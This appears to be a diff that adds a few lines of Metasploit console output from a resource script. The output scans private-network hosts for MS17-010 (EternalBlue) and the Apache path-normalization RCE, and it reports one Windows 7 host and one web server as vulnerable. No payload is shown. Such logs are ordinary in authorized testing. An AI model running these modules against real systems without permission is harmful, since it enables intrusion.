@@ -1,0 +1,5 @@
+[*] resource (redforge_checks.rc)> use auxiliary/scanner/smb/smb_ms17_010
+[+] 10.10.2.20:445        - Host is likely VULNERABLE to MS17-010! - Windows 7 Professional 7601 Service Pack 1 x64 (64-bit)
+[*] 10.10.2.20:445        - Scanned 1 of 1 hosts (100% complete)
+[*] resource (redforge_checks.rc)> use exploit/multi/http/apache_normalize_path_rce
+[+] 10.10.1.10:80 - The target is vulnerable.
